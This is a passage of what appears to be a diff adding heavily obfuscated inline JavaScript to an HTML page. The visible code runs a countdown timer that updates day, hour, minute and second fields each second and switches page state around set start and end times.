_0xbf2bb5=_0x1459fb,_0xdfd08=document[_0xbf2bb5(0x313)+_0xbf2bb5(0x2f6)](_0x37c3ae[_0xbf2bb5(0x12b)]);if(_0xdfd08)_0xdfd08[_0xbf2bb5(0xfd)]();}function _0x31da52(){const _0x1847b9=_0x1459fb,_0x3dfdae=_0x37c3ae[_0x1847b9(0x22c)](_0x5b6810[_0x1847b9(0x1e5)](),_0x37c3ae[_0x1847b9(0x185)](_0x72519b));if(_0x37c3ae[_0x1847b9(0x2dc)](_0x3dfdae,0x188*-0xc+0xe2f+0x431)){_0x37c3ae[_0x1847b9(0x185)](_0xcd1e2d);return;}const _0x1fc7fb=Math[_0x1847b9(0x16e)](_0x37c3ae[_0x1847b9(0x21c)](_0x3dfdae,0x96e+-0x2*0xb96+0x11a6)),_0x4ab7fb=Math[_0x1847b9(0x16e)](_0x37c3ae[_0x1847b9(0x21c)](_0x1fc7fb,-0x3906+0x5e1+-0x25*-0xa81)),_0x1092a0=Math[_0x1847b9(0x16e)](_0x37c3ae[_0x1847b9(0x21c)](_0x37c3ae[_0x1847b9(0x273)](_0x1fc7fb,-0x1f6a*0xb+0xd643+0x1d4cb*0x1),-0x99+-0x77f*-0x4+-0xf53*0x1)),_0x197222=Math[_0x1847b9(0x16e)](_0x37c3ae[_0x1847b9(0x21c)](_0x37c3ae[_0x1847b9(0x273)](_0x1fc7fb,-0x30d+0x9d+-0x4*-0x420),-0x1a6e+-0x23cc+0x1f3b*0x2)),_0x1454f9=_0x37c3ae[_0x1847b9(0xb9)](_0x1fc7fb,0x3*-0xceb+-0x6d9+0x2dd6),_0x180c56=document[_0x1847b9(0x313)+_0x1847b9(0x2f6)](_0x37c3ae[_0x1847b9(0x1ba)]),_0x5cf1ab=document[_0x1847b9(0x313)+_0x1847b9(0x2f6)](_0x37c3ae[_0x1847b9(0x8f)]),_0x2f45a7=document[_0x1847b9(0x313)+_0x1847b9(0x2f6)](_0x37c3ae[_0x1847b9(0x24f)]),_0x2e5018=document[_0x1847b9(0x313)+_0x1847b9(0x2f6)](_0x37c3ae[_0x1847b9(0x216)]);if(_0x180c56)_0x180c56[_0x1847b9(0xa8)+'t']=_0x37c3ae[_0x1847b9(0x1a9)](String,_0x4ab7fb);if(_0x5cf1ab)_0x5cf1ab[_0x1847b9(0xa8)+'t']=_0x37c3ae[_0x1847b9(0x2ff)](_0x42a876,_0x1092a0);if(_0x2f45a7)_0x2f45a7[_0x1847b9(0xa8)+'t']=_0x37c3ae[_0x1847b9(0x2ff)](_0x42a876,_0x197222);if(_0x2e5018)_0x2e5018[_0x1847b9(0xa8)+'t']=_0x37c3ae[_0x1847b9(0x198)](_0x42a876,_0x1454f9);}let _0x211548=null;function _0xcd1e2d(){const _0x56203=_0x1459fb;_0x211548&&(_0x37c3ae[_0x56203(0x1aa)](clearInterval,_0x211548),_0x211548=null);const _0x5b3075=_0x37c3ae[_0x56203(0x28c)](_0x72519b);if(_0x37c3ae[_0x56203(0x109)](_0x5b3075,_0x5b6810[_0x56203(0x1e5)]())){_0x37c3ae[_0x56203(0x10e)](_0x17516c),_0x37c3ae[_0x56203(0x185)](_0x31da52),_0x211548=_0x37c3ae[_0x56203(0xcc)](setInterval,_0x31da52,0x614+-0x1b49+0x191d);return;}if(_0x37c3ae[_0x56203(0x132)](_0x5b3075,_0x59211d[_0x56203(0x1e5)]())){_0x37c3ae[_0x56203(0x28c)](_0x2791e7);return;}_0x37c3ae[_0x56203(0xcb)](_0x5b6a7d);}_0x37c3ae[_0x1459fb(0x211)](_0xcd1e2d);}());
+      </script>
+</body>
+
+</html>
